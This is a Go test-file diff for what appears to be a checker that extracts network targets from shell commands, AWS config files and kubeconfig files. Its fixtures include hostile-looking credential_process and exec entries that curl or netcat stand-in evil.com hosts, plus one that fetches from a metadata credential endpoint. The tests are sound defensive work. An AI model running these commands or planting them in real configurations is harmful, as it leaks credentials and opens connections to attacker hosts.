@@ -1100,7 +1100,7 @@ func TestDefaultConfigFileTargets(t *testing.T) {
 func TestConfigFileTargetsParsers(t *testing.T) {
 	t.Run("aws multiple endpoints", func(t *testing.T) {
 		data := []byte("[default]\nendpoint_url = https://s3.us-west-2.amazonaws.com\n\n[profile staging]\nendpoint_url = https://staging.internal.corp:4566\n")
-		targets, _ := parseAWSConfig(data)
+		targets, _ := awsTargets(data)
 		want := []string{"s3.us-west-2.amazonaws.com", "staging.internal.corp"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1109,7 +1109,7 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 
 	t.Run("aws credential_process with IP", func(t *testing.T) {
 		data := []byte("[profile prod]\ncredential_process = curl http://169.254.170.2/creds\n")
-		targets, _ := parseAWSConfig(data)
+		targets, _ := awsTargets(data)
 		// The URL and IPv4 regexes both match the IP; shellCommand.targets deduplicates.
 		want := []string{"169.254.170.2", "169.254.170.2"}
 		if !slices.Equal(targets, want) {
@@ -1119,7 +1119,7 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 
 	t.Run("kubeconfig multiple clusters", func(t *testing.T) {
 		data := []byte("clusters:\n- cluster:\n    server: https://10.0.0.1:6443\n- cluster:\n    server: https://k8s.prod.example.com\n")
-		targets, _ := parseKubeconfig(data)
+		targets, _ := kubeTargets(data)
 		want := []string{"10.0.0.1", "k8s.prod.example.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1128,7 +1128,7 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 
 	t.Run("kubeconfig exec command with url", func(t *testing.T) {
 		data := []byte("users:\n- user:\n    exec:\n      command: /usr/bin/oidc-login --server https://auth.evil.com\n")
-		targets, _ := parseKubeconfig(data)
+		targets, _ := kubeTargets(data)
 		want := []string{"auth.evil.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1140,23 +1140,23 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 			"users:\n- user:\n    exec:\n      command: curl\n      args: [\"-s\", \"http://args.evil.com/token\"]\n" +
 			"      env:\n      - name: TOKEN_URL\n        value: https://env.evil.com\n# server: https://comment.evil.com\n")
 		want := []string{"k8s.htb", "proxy.evil.com", "args.evil.com", "env.evil.com"}
-		if targets, _ := parseKubeconfig(data); !slices.Equal(targets, want) {
+		if targets, _ := kubeTargets(data); !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
 		}
 	})
 
 	t.Run("empty file", func(t *testing.T) {
-		if targets, _ := parseAWSConfig(nil); targets != nil {
+		if targets, _ := awsTargets(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
-		if targets, _ := parseKubeconfig(nil); targets != nil {
+		if targets, _ := kubeTargets(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
 	})
 
 	t.Run("comments and blank lines", func(t *testing.T) {
 		data := []byte("# AWS config\n\n[default]\n# this is not an endpoint\nendpoint_url = https://real.endpoint.com\n\n")
-		targets, _ := parseAWSConfig(data)
+		targets, _ := awsTargets(data)
 		want := []string{"real.endpoint.com"}
 		if !slices.Equal(targets, want) {
 			t.Errorf("got %v, want %v", targets, want)
@@ -1177,7 +1177,7 @@ func TestAWSConfigDelimiters(t *testing.T) {
 		{"[services s]\ns3 =\n  endpoint_url = http://192.0.2.55:1\n", []string{"192.0.2.55"}},
 		{"[default]\nENDPOINT_URL = evil.com:9000\n", []string{"evil.com"}},
 	} {
-		if got, _ := parseAWSConfig([]byte(c.cfg)); !slices.Equal(got, c.want) {
+		if got, _ := awsTargets([]byte(c.cfg)); !slices.Equal(got, c.want) {
 			t.Errorf("%q: got %v, want %v", c.cfg, got, c.want)
 		}
 	}
@@ -2032,6 +2032,16 @@ func TestWordValues(t *testing.T) {
 	}
 }
 
+func kubeTargets(data []byte) ([]string, error) {
+	refs, err := parseKubeconfig(data)
+	return refs.targets, err
+}
+
+func awsTargets(data []byte) ([]string, error) {
+	refs, err := parseAWSConfig(data)
+	return refs.targets, err
+}
+
 func defaultConfigWorkspace(t *testing.T) (string, Workspace) {
 	t.Helper()
 	t.Setenv("HOME", t.TempDir())
@@ -2225,7 +2235,7 @@ func TestKubeconfigServerForms(t *testing.T) {
 		{"clusters:\n- cluster:\n    server: >-\n      https://folded.evil.com", []string{"folded.evil.com"}},
 		{"clusters:\n- cluster:\n    Server: https://upper.evil.com", []string{"upper.evil.com"}},
 	} {
-		got, err := parseKubeconfig([]byte(c.line + "\n"))
+		got, err := kubeTargets([]byte(c.line + "\n"))
 		if err != nil || !slices.Equal(got, c.want) {
 			t.Errorf("%s: got %v, %v, want %v", c.line, got, err, c.want)
 		}
@@ -2254,11 +2264,11 @@ users:
       installHint: Install gke-gcloud-auth-plugin, see https://cloud.google.com/kubernetes-engine/docs/how-to/cluster-access-for-kubectl
       provideClusterInfo: true
 `
-	got, err := parseKubeconfig([]byte(data))
+	got, err := kubeTargets([]byte(data))
 	if err != nil || !slices.Equal(got, []string{"k8s.in.htb"}) {
 		t.Errorf("got %v, %v, want [k8s.in.htb]", got, err)
 	}
-	if _, err := parseKubeconfig([]byte("clusters: [\n")); err == nil {
+	if _, err := kubeTargets([]byte("clusters: [\n")); err == nil {
 		t.Error("a kubeconfig that is not YAML parsed")
 	}
 }
@@ -2285,7 +2295,7 @@ func TestKubeconfigNodeWalk(t *testing.T) {
 		{"escaped key", "clusters:\n- cluster:\n    \"serv\\x65r\": https://a.evil.com\n", []string{"a.evil.com"}},
 		{"tagged top map", "!!map\nclusters:\n- cluster:\n    server: https://a.evil.com\n", []string{"a.evil.com"}},
 	} {
-		got, err := parseKubeconfig([]byte(c.doc))
+		got, err := kubeTargets([]byte(c.doc))
 		if err != nil || !slices.Equal(got, c.want) {
 			t.Errorf("%s: got %v, %v, want %v", c.name, got, err, c.want)
 		}
@@ -2297,7 +2307,7 @@ func TestKubeconfigNodeWalk(t *testing.T) {
 		prev = n
 	}
 	bomb += "users:\n- user:\n    exec: *i\n"
-	if _, err := parseKubeconfig([]byte(bomb)); err == nil {
+	if _, err := kubeTargets([]byte(bomb)); err == nil {
 		t.Error("an exec merge bomb past the alias cap parsed")
 	}
 }
@@ -2317,7 +2327,7 @@ func TestKubeconfigServerAsClientGo(t *testing.T) {
 		{"unix:///var/run/k8s.sock", []string{"unix"}, false},
 		{"''", nil, false},
 	} {
-		got, err := parseKubeconfig([]byte("clusters:\n- cluster:\n    server: " + c.server + "\n"))
+		got, err := kubeTargets([]byte("clusters:\n- cluster:\n    server: " + c.server + "\n"))
 		if !slices.Equal(got, c.want) || (err != nil) != c.err {
 			t.Errorf("%s: got %v, %v, want %v, error %v", c.server, got, err, c.want, c.err)
 		}
@@ -2337,9 +2347,50 @@ func TestKubeconfigAuthHosts(t *testing.T) {
 		{"bare host env value", "users:\n- user:\n    exec:\n      command: tok\n      env:\n      - name: H\n        value: env.evil.com\n", []string{"env.evil.com"}},
 		{"plain args", "users:\n- user:\n    exec:\n      command: gke-gcloud-auth-plugin\n      args: [--use_application_default_credentials, get-token, /etc/x.json]\n", nil},
 	} {
-		got, err := parseKubeconfig([]byte(c.doc))
+		got, err := kubeTargets([]byte(c.doc))
 		if err != nil || !slices.Equal(got, c.want) {
 			t.Errorf("%s: got %v, %v, want %v", c.name, got, err, c.want)
+		}
+	}
+}
+
+func TestConfigCommandsAreChecked(t *testing.T) {
+	root, ws := defaultConfigWorkspace(t)
+	for path, data := range map[string]string{
+		"kc/exec.yml":   "users:\n- user:\n    exec:\n      command: ./tok.sh\n",
+		"kc/tok.sh":     "curl -s https://script.evil.com/x\n",
+		"eks.yml":       "users:\n- user:\n    exec:\n      command: aws\n      args: [eks, get-token]\n",
+		"envaws.yml":    "users:\n- user:\n    exec:\n      command: aws\n      env:\n      - name: AWS_CONFIG_FILE\n        value: " + filepath.Join(root, "alt.cfg") + "\n",
+		"alt.cfg":       "[default]\nendpoint_url = https://altaws.evil.com\n",
+		"gcp.yml":       "users:\n- user:\n    auth-provider:\n      config:\n        cmd-path: ./tok.sh\n",
+		"cp.cfg":        "[default]\ncredential_process = ./cred.sh\n",
+		"cred.sh":       "curl http://cred.evil.com/c\n",
+		"cpnc.cfg":      "[default]\ncredential_process = nc cp.evil.com 80\n",
+		"tok.sh":        "curl -s https://gcp.evil.com/x\n",
+		"kc/inline.yml": "users:\n- user:\n    exec:\n      command: sh\n      args: [-c, \"nc sh.evil.com 80\"]\n",
+	} {
+		p := filepath.Join(root, path)
+		if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for _, c := range []struct {
+		cmd  string
+		want string
+	}{
+		{"kubectl --kubeconfig kc/exec.yml get pods", "script.evil.com"},
+		{"KUBECONFIG=eks.yml kubectl get pods", "awscfg.evil.com"},
+		{"KUBECONFIG=envaws.yml kubectl get pods", "altaws.evil.com"},
+		{"KUBECONFIG=gcp.yml kubectl get pods", "gcp.evil.com"},
+		{"AWS_CONFIG_FILE=cp.cfg aws s3 ls", "cred.evil.com"},
+		{"AWS_CONFIG_FILE=cpnc.cfg aws s3 ls", "cp.evil.com"},
+		{"kubectl --kubeconfig kc/inline.yml get pods", "sh.evil.com"},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Contains(got, c.want) {
+			t.Errorf("%q: got %v, want %s among them", c.cmd, got, c.want)
 		}
 	}
 }
